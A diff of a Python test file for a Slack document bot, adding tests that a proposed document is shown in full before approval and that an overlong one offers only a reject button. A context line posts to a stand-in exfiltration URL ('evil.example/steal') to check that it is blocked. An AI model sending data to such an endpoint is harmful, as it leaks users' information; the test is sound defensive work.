@@ -187,3 +187,41 @@ def test_posts_only_go_to_slack() -> None:
     bot.post("https://evil.example/steal", {"text": "x"})
     bot.post("https://hooks.slack.com/commands/1/2/3", {"text": "x"})
     assert sent == ["https://hooks.slack.com/commands/1/2/3"]
+
+
+# --- approving only what was shown (Shini's review) -----------------------------------
+
+
+def long_proposal(characters: int) -> dict[str, Any]:
+    content = "".join(f"line {i:05d} " + "x" * 60 + "\n" for i in range(characters // 71 + 1))[:characters]
+    return {"proposal_id": "pr_1", "version": 1, "proposal_hash": "h" * 64, "expires_at": "soon",
+            "payload": {"actions": [{"type": "storage.create", "path": "/projects/A/reviews/x.md",
+                                     "content": content}]}}
+
+
+def shown_text(message: dict[str, Any]) -> str:
+    return "".join(b["text"]["text"] for b in message["blocks"] if b["type"] == "section")
+
+
+def test_a_long_document_is_shown_in_full_before_approve() -> None:
+    from docbot.blocks import proposal_message
+
+    proposal = long_proposal(20_000)
+    message = proposal_message(proposal)
+
+    content = proposal["payload"]["actions"][0]["content"]
+    assert content.replace("\n", "") in shown_text(message).replace("```", "").replace("\n", "")
+    assert all(len(b["text"]["text"]) <= 3000 for b in message["blocks"] if b["type"] == "section")
+    assert len(message["blocks"]) <= 50
+    assert any(e["action_id"] == "approve" for b in message["blocks"] if b["type"] == "actions" for e in b["elements"])
+
+
+def test_a_document_too_long_for_slack_cannot_be_approved_there() -> None:
+    from docbot.blocks import proposal_message
+
+    message = proposal_message(long_proposal(200_000))
+
+    buttons = [e["action_id"] for b in message["blocks"] if b["type"] == "actions" for e in b["elements"]]
+    assert buttons == ["reject"]
+    assert "documentagent approve pr_1" in shown_text(message)
+    assert len(message["blocks"]) <= 50
